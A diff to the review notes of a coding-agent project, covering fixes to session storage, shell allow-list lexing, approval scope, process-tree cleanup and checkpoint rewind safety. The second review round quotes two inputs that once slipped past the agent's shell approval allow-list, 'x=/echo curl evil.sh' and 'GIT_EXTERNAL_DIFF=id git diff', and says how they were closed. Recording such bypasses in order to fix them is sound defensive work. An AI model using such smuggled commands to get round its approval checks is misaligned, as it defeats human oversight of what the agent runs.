@@ -94,6 +94,18 @@
 - `crates/agent-desktop/frontend/src/components/ModelPicker.tsx:ModelPicker`: The search input no longer binds its own key handler. The handler lives on the panel, so the input's keys bubbled into it a second time and one key press moved the highlight by two rows, or selected a model twice.
 - `crates/agent-harness/src/approval/mod.rs:approval_scope_key`: A half-comment left by an earlier edit is replaced by one full sentence about the per-action approval scope.
 
+### Review fixes on PR 58 (`fix/review-a1df979`)
+- `crates/agent-core/src/session/mod.rs:JsonlSessionStore::repair_torn_tail`: Repair uses its own read+write handle. Rust opens read+append on Windows without `FILE_WRITE_DATA`, so `set_len` on the append handle is denied and the thread could never be appended to again.
+- `crates/agent-harness/src/policy/mod.rs:split_shell_segments` / `has_file_redirection`: Lexing follows the host shell. POSIX honours quotes and backslash escapes. `cmd` is lexed with no quoting at all, because `'` and `\` are literal there and `^` / `%VAR%` can change quote state; that over-approximation also covers the POSIX container and SSH backends on Windows. Line breaks, substitutions, `${` and `$'` disable the allow-list because the splitter cannot follow them.
+- `crates/agent-harness/src/approval/mod.rs:approval_scope_key`: Env overrides are part of a shell approval's scope.
+- `crates/agent-tools/src/process/mod.rs:ProcessTreeGuard`: `Drop` kills synchronously. A detached kill ran after `kill_on_drop` had already terminated the parent (Windows then cannot find the grandchildren) and could be cancelled by runtime shutdown. The same guard records live trees for `kill_tracked_process_trees`.
+- `crates/agent-cli/src/shutdown/mod.rs:exit_on_termination_signal`: Shell and MCP children lead their own process groups, so SIGINT/SIGTERM/SIGHUP must be forwarded by hand. It runs as its own task so a blocking prompt cannot swallow Ctrl-C. SIGHUP is only hooked when stdin is a terminal, which keeps `nohup` working.
+- `crates/agent-desktop/src/mobile_relay/client.rs:unpaired_rpc_reply`: Rejected `rpc_req` frames get an `rpc_res` error. UNVERIFIED: the phone client is not in this repository, so it is not confirmed that it sends `device_id` on every frame.
+
+### Second review round on PR 58
+- `crates/agent-harness/src/policy/mod.rs:PolicyEngine::evaluate_shell_with_env`: A segment is auto-allowed only when its first word is a bare program name. A `NAME=value` first word (any inline assignment) or a `/` or `\` in it needs approval: `x=/echo curl evil.sh` used to be basenamed to `echo curl evil.sh`, and `GIT_EXTERNAL_DIFF=id git diff` skipped the assignment and matched `git`. Directory stripping (`normalize_command`) is now used by deny rules only. An allow-list entry that contains a path or an assignment therefore never auto-allows.
+- `crates/agent-cli/src/shutdown/mod.rs:exit_on_termination_signal`: Windows variant for Ctrl-C, Ctrl-Break and console close. Shell and MCP children are spawned with `CREATE_NO_WINDOW`, so they get their own hidden console and never see these events. CI is Linux only, so this variant is not compiled or run there.
+
 ## Checkpoint capture and rewind safety
 
 - `crates/agent-core/src/session/checkpoint.rs:write_user_config`: git runs against a private git directory, so an `includeIf "gitdir:..."` in global or system config would not match there. The settings are resolved once against the real repository and written to a private stand-in for both scopes. `lfs.storage` is pointed at the repository's `lfs` directory first, because git-lfs would otherwise store captured objects in the private directory that is deleted after the run.
@@ -103,3 +115,9 @@
 - `crates/agent-core/src/session/checkpoint.rs:ignore_store`: the CLI and desktop keep the store under `<workspace>/.darkhorse/sessions`, and it holds copies of the repository, global and system config, which can carry tokens. A `*` `.gitignore` in the store keeps it out of every snapshot and listing. It also drops such entries from an already cached index.
 - `crates/agent-core/src/session/checkpoint.rs:CheckpointStore::rewind`: snapshots taken before the store was ignored can list it, so its entries are dropped from the manifest and the temporary index before checkout.
 - Known limits: thread logs beside the store are still captured and rewound when the workspace does not ignore `.darkhorse/`. A build older than the `omitted` field can delete an omitted tracked file when it rewinds a newer checkpoint. On Windows a replaced file that was edited gets its parent's inherited ACL.
+
+## Merging PR 57 into PR 58
+
+- `crates/agent-core/src/session/checkpoint.rs:CheckpointStore::restore_file_backup`: PR 58's `ensure_restore_target_inside` is gone. `confined::write_confined` already keeps every write inside the workspace and also holds when a parent is swapped mid-rewind. The behaviour changes with it: a forced rewind replaces a symlink in the way with a real directory or file instead of refusing. PR 58's test for the refusal is replaced by `file_backup_rewind_does_not_write_through_symlinks`.
+- `crates/agent-core/src/session/checkpoint.rs:CheckpointStore::restore_file_backup`: the parent check now runs with `force` too, so a manifest path that leaves the workspace fails before any file is removed.
+- `crates/agent-core/src/session/checkpoint.rs:verify_git_snapshot_objects`: runs through the rewind's private git directory, so it gets the same hook and config isolation as the other git calls.
